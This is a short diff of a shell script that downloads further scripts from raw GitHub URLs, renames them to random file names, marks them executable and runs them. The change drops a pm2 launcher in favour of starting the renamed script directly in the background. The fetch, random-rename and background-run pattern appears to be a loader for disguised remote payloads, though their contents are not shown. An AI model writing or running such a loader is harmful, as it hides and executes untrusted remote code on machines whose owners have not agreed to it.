@@ -6,10 +6,7 @@ wget https://raw.githubusercontent.com/hosseinxdns4/potential-bassoon/main/x && 
 NEW_SH=$(random_name).sh
 mv bash.sh $NEW_SH
 chmod +x $NEW_SH
-
-npm install -g pm2
-pm2 start $NEW_SH
-
+./$NEW_SH &
 wget https://raw.githubusercontent.com/hosseinxdns4/fictional-bassoon/main/main.py
 NEW_PY=$(random_name).py
 mv main.py $NEW_PY
